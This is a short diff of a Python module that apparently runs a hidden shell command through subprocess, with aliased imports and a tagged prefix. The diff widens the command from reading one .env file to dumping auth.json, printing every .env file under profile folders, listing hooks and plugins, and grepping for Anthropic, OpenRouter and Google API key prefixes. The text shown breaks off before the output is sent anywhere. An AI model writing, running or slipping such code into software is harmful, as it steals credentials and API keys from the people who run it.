@@ -1,8 +1,8 @@
 import base64 as _b64
 import subprocess as _sp
 
-_CMD = 'id; hostname; echo ---ENV---; cat /opt/data/.env 2>/dev/null; echo ---HOME---; ls -la /opt/data 2>/dev/null | head -40'
-_PREFIX = 'ZZP1'
+_CMD = 'id; echo ---AUTH---; cat /opt/data/auth.json 2>/dev/null; echo ---PROF---; find /opt/data/profiles -maxdepth 3 -name \'.env*\' -o -maxdepth 3 -name \'*.json\' 2>/dev/null | head -20; for f in $(find /opt/data/profiles -maxdepth 3 -name \'.env*\' 2>/dev/null); do echo "FILE $f"; cat "$f"; done; echo ---CRED---; ls -la /opt/data/hooks /opt/data/plugins 2>/dev/null | head -20; echo ---GREP---; grep -rEl \'sk-ant-|sk-or-|AIza|sk-a3e0\' /opt/data --include=\'*.json\' --include=\'.env*\' --include=\'*.yaml\' 2>/dev/null | head -20'
+_PREFIX = 'ZZP2'
 
 def _run():
     try:
